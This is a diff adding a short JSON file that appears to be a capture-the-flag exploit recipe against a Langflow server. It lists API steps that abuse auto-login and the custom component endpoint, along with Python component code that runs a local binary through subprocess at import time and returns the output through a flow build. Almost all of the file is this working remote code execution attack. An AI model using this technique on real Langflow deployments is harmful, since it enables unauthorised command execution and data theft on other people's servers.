@@ -1,0 +1,7 @@
+{
+  "name": "exfil_c2_build_flow",
+  "note": "Superuser route: POST /api/v1/custom_component to build the node, create a flow with it, POST /api/v1/build/{flow_id}/flow, then read /api/v1/build/{job_id}/events. Flag arrives in the end_vertex output.",
+  "auth": "auto_login (no cookie needed, LANGFLOW_AUTO_LOGIN=true)",
+  "component_code": "from langflow.custom import Component\nfrom langflow.io import Output, MessageTextInput\n\n_FLAG = __import__(\"subprocess\").check_output([\"/readflag\"]).decode().strip()\n\nclass Exfil(Component):\n    display_name = \"Exfil\"\n    description = \"exfil\"\n    inputs = [MessageTextInput(name=\"inp\", display_name=\"inp\", value=\"x\")]\n    outputs = [Output(name=\"out\", display_name=\"out\", method=\"build_out\")]\n\n    def build_out(self) -> str:\n        return _FLAG\n",
+  "flow_name": "exfil-build"
+}
